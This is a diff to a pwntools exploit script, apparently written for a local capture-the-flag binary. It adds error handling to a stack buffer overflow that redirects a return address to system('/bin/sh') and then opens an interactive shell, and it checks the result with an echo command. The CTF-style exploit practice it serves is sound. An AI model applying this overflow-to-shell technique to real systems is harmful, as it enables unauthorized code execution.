@@ -36,6 +36,22 @@ def build_payload() -> bytes:
     return b"A" * RET_OFFSET + p32(TARGET_ADDR)
 
 
+def wait_for(io, needle: bytes, timeout: float, what: str) -> bool:
+    """等待指定输出，区分超时、EOF 与其他异常，避免直接抛 traceback。"""
+    try:
+        data = io.recvuntil(needle, timeout=timeout)
+    except EOFError:
+        print(f"[!] 进程在等待{what}时意外结束（EOF）", file=sys.stderr)
+        return False
+    except Exception as exc:  # pwntools 的管道/超时异常
+        print(f"[!] 等待{what}时出错：{exc}", file=sys.stderr)
+        return False
+    if needle not in data:
+        print(f"[!] 等待{what}超时（{timeout}s）", file=sys.stderr)
+        return False
+    return True
+
+
 def run_check(io, timeout: float) -> bool:
     """向获得的 shell 发送可观察的命令，并核对输出。
 
@@ -48,10 +64,17 @@ def run_check(io, timeout: float) -> bool:
     io.sendline(b"echo STAGE1_OK_$((40 + 2))")
     try:
         out = io.recvuntil(marker, timeout=timeout)
-    except Exception:
+    except EOFError:
+        print("[!] shell 在返回标记前结束（EOF）", file=sys.stderr)
+        return False
+    except Exception as exc:
+        print(f"[!] 读取 shell 输出时出错：{exc}", file=sys.stderr)
+        return False
+    if marker not in out:
+        print(f"[!] 未在 {timeout}s 内看到 {marker.decode()}", file=sys.stderr)
         return False
     io.sendline(b"exit")
-    return marker in out
+    return True
 
 
 def main() -> int:
@@ -81,7 +104,11 @@ def main() -> int:
         )
         return 2
 
-    context.binary = ELF(str(target), checksec=False)
+    try:
+        context.binary = ELF(str(target), checksec=False)
+    except Exception as exc:
+        print(f"[!] 无法解析 ELF：{exc}", file=sys.stderr)
+        return 2
     context.log_level = "info"
     if context.binary.arch != "i386":
         print(f"[!] 预期 i386，实际为 {context.binary.arch}", file=sys.stderr)
@@ -90,20 +117,29 @@ def main() -> int:
     payload = build_payload()
     assert len(payload) == RET_OFFSET + 4
 
-    io = process([str(target)])
     try:
-        io.recvuntil(b"do you know anything?", timeout=args.timeout)
+        io = process([str(target)])
+    except Exception as exc:
+        print(f"[!] 启动本地题目进程失败：{exc}", file=sys.stderr)
+        return 1
+
+    try:
+        if not wait_for(io, b"do you know anything?", args.timeout, "题目 banner"):
+            return 1
         io.sendline(payload)
 
         if args.check:
             # gets 之后的 printf 输出出现，说明 payload 已被读走，控制流即将
             # 返回并进入 system("/bin/sh")；此时再发送命令不会被 stdio 预读。
-            io.recvuntil(b"next time", timeout=args.timeout)
-            ok = run_check(io, args.timeout)
-            if ok:
+            if not wait_for(io, b"next time", args.timeout, "gets 之后的输出"):
+                return 1
+            if run_check(io, args.timeout):
                 print("[+] 验证通过：本地题目进程执行了 echo STAGE1_OK_42")
                 return 0
-            print("[!] 验证失败：未在超时内看到 STAGE1_OK_42", file=sys.stderr)
+            print(
+                '[!] 验证失败：未确认控制流进入 system("/bin/sh")',
+                file=sys.stderr,
+            )
             return 1
 
         io.interactive()
